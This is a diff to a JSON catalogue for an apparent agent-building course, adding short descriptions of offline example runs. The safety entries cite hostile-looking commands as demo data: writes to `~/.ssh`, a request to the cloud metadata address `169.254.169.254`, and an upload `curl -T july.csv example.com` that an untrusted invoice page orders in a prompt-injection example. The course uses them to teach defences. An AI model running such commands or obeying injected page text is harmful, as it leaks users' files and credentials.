@@ -260,6 +260,7 @@
       ],
       "doc": "docs/phase2-tools.md",
       "example": "uv run python -m examples.03_tools --offline",
+      "exampleAbout": "Offline: one model request asks for add(2, 3); the example runs that call and prints its result, 5, and sends nothing back to the model.",
       "reading": [
         {
           "source": "LangChain",
@@ -374,6 +375,7 @@
       ],
       "doc": "docs/phase3-agent-loop.md",
       "example": "uv run python -m examples.04_agent_loop --offline",
+      "exampleAbout": "Offline: three model requests: two independent add calls, then add(5, 9) on their results, then the answer, (2 + 3) + (4 + 5) = 14.",
       "reading": [
         {
           "source": "Claude Agent SDK",
@@ -2125,7 +2127,7 @@
       },
       "doc": "docs/phase5-safety.md",
       "example": "uv run python -m examples.08_safety",
-      "exampleAbout": "The user rejects `cat > ~/.ssh/config`, whose text writes outside the project, and approves `sh setup.sh`, whose text does not: both of the script’s writes land, one in `~/.ssh`. A third call, get_text to `169.254.169.254`, is refused by the tool itself, since that address hands out a cloud machine’s keys. A callback stands in for the user, and `~` is a temporary folder, never your own.",
+      "exampleAbout": "Offline: the user rejects `cat > ~/.ssh/config`, whose text writes outside the project, and approves `sh setup.sh`, whose text does not: both of the script’s writes land, one in `~/.ssh`. A third call, get_text to `169.254.169.254`, is refused by the tool itself, since that address hands out a cloud machine’s keys. A callback stands in for the user, and `~` is a temporary folder, never your own.",
       "reading": [
         {
           "source": "Codex",
@@ -2204,7 +2206,7 @@
       },
       "doc": "docs/phase15-capabilities.md",
       "example": "uv run python -m examples.23_capabilities",
-      "exampleAbout": "Ada’s rule lets run_command start only sh and cat. `curl example.com` is refused before anyone is asked; `sh setup.sh` passes, Ada approves it, and both its writes land, one outside the project: the rule read only the call. A callback stands in for Ada, and the run works in a temporary project folder.",
+      "exampleAbout": "Offline: Ada’s rule lets run_command start only sh and cat. `curl example.com` is refused before anyone is asked; `sh setup.sh` passes, Ada approves it, and both its writes land, one outside the project: the rule read only the call. A callback stands in for Ada, and the run works in a temporary project folder.",
       "reading": [
         {
           "source": "Claude Code",
@@ -2249,7 +2251,7 @@
       "concepts": [],
       "doc": "docs/phase5-safety.md",
       "example": "uv run python -m examples.08_safety --sandbox auto",
-      "exampleAbout": "With `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and the script’s write to `.ssh` stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
+      "exampleAbout": "Offline: with `--sandbox auto` the commands run in bubblewrap or Seatbelt, where one is available, and nobody is asked: `setup.md` lands in the project, and the script’s write to `.ssh` stops in the sandbox. Without one, the first line says every command needs approval, and the script’s write outside lands. Where auto finds none but Docker runs, `--sandbox docker` shows the stop: `sh setup.sh` exits 2.",
       "moreExamples": [
         {
           "example": "uv run python -m examples.23_capabilities --sandbox auto",
@@ -2339,7 +2341,7 @@
       },
       "doc": "docs/phase15-capabilities.md",
       "example": "uv run python -m examples.23_capabilities --page --sandbox auto",
-      "exampleAbout": "With `--page` the model first reads the hotel’s invoice page, whose text comes back labeled untrusted data. The upload the page orders, `curl -T july.csv example.com`, is refused by Ada’s rule, and `cat > draft.md` passes. With `--sandbox auto` the commands run in bubblewrap or Seatbelt where one is available, and nobody is asked; without one, Ada is asked.",
+      "exampleAbout": "Offline: with `--page` the model first reads the hotel’s invoice page, whose text comes back labeled untrusted data. The upload the page orders, `curl -T july.csv example.com`, is refused by Ada’s rule, and `cat > draft.md` passes. With `--sandbox auto` the commands run in bubblewrap or Seatbelt where one is available, and nobody is asked; without one, Ada is asked.",
       "reading": [
         {
           "source": "Claude API",
@@ -6281,6 +6283,7 @@
       ],
       "doc": "docs/reference/shared-budget.md",
       "example": "uv run python -m examples.29_shared_budget",
+      "exampleAbout": "Offline: a parent and two child runs share one 800-token allowance. Child b is refused while child a’s tokens are held, and a stream that loses its connection stops every request until the host settles its cost.",
       "reading": [
         {
           "source": "Claude Agent SDK",
@@ -6446,6 +6449,7 @@
       ],
       "doc": "docs/phase27-orchestration.md",
       "example": "uv run python -m examples.76_drive_harness",
+      "exampleAbout": "Offline: drive an outside harness as a worker, one process for each turn; a scripted harness stands in for the Codex CLI.",
       "moreExamples": [
         {
           "example": "uv run python -m examples.82_own_agent_worker",
@@ -6552,6 +6556,7 @@
       ],
       "doc": "docs/phase27-orchestration.md",
       "example": "uv run python -m examples.77_isolate_workers",
+      "exampleAbout": "Offline: Kim asks in one sentence, and the orchestrator turns it into three tasks, each for a worker in a worktree of its own, two workers at a time.",
       "reading": [
         {
           "source": "X",
@@ -6657,6 +6662,7 @@
       ],
       "doc": "docs/phase27-orchestration.md",
       "example": "uv run python -m examples.78_merge_queue",
+      "exampleAbout": "Offline: Kim says “merge them”, and three branches go through a merge queue, reviewed, merged and checked one at a time.",
       "reading": [
         {
           "source": "X",
@@ -6792,6 +6798,7 @@
       ],
       "doc": "docs/phase27-orchestration.md",
       "example": "uv run python -m examples.79_call_orchestrator",
+      "exampleAbout": "Offline: a worker asks a question and ends its turn, the orchestrator passes it to Kim, and her answer resumes the worker.",
       "moreExamples": [
         {
           "example": "uv run python -m examples.80_ask_a_worker",
@@ -6887,6 +6894,7 @@
       "codeFolds": [],
       "doc": "docs/phase27-orchestration.md",
       "example": "uv run python -m examples.81_switch_harnesses",
+      "exampleAbout": "Offline: one conversation moves from one harness to another and back.",
       "reading": [
         {
           "source": "T3 Code",
@@ -7049,6 +7057,7 @@
       },
       "doc": "docs/phase23-prompts-and-skills.md",
       "example": "uv run python -m examples.60_optimize_prompt",
+      "exampleAbout": "Offline: the agent rewrites its system prompt from failed trials, and a held-out split keeps out a rewrite that only passes the tasks it was tuned on.",
       "reading": [
         {
           "source": "Claude Code",
@@ -7173,6 +7182,7 @@
       },
       "doc": "docs/phase23-prompts-and-skills.md",
       "example": "uv run python -m examples.61_skills_from_experience",
+      "exampleAbout": "Offline: a skill is drafted only from a run the folder shows was done, and admitted only when no held-out task does worse with it and a person approves.",
       "reading": [
         {
           "source": "Claude Code",
